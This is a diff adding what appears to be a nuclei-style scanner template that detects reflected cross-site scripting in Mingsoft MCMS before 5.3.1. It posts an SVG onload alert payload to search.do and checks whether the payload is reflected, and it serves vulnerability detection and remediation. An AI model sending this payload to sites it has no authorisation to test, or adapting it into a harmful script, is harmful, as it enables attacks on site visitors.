@@ -1,0 +1,56 @@
+id: mcms-search-xss
+name: Mingsoft MCMS < 5.3.1 - Cross-Site Scripting
+author: ritikchaddha
+severity: medium
+description: A vulnerability classified as problematic has been found in Mingsoft MCMS up to 5.3.1. This affects an unknown part of the file search.do of the component HTTP POST Request Handler.
+tags:
+- mingsoft
+- mcms
+- xss
+- vuln
+- nuclei
+references:
+- https://gitee.com/mingSoft/MCMS/issues/I5MT8Y
+info:
+  cwe-id: CWE-79
+  cvss-score: 6.1
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N
+  remediation: 'We recommend that you update to the latest version 5.4 or above.
+
+    '
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'POST /mcms/search.do HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    content_title=1"><sVg/Onload=alert`document.domain`></p>'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - '><sVg/Onload=alert`document.domain`>'
+  - type: dsl
+    dsl:
+    - contains(content_type, "text/html")
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "mingsoft.net")
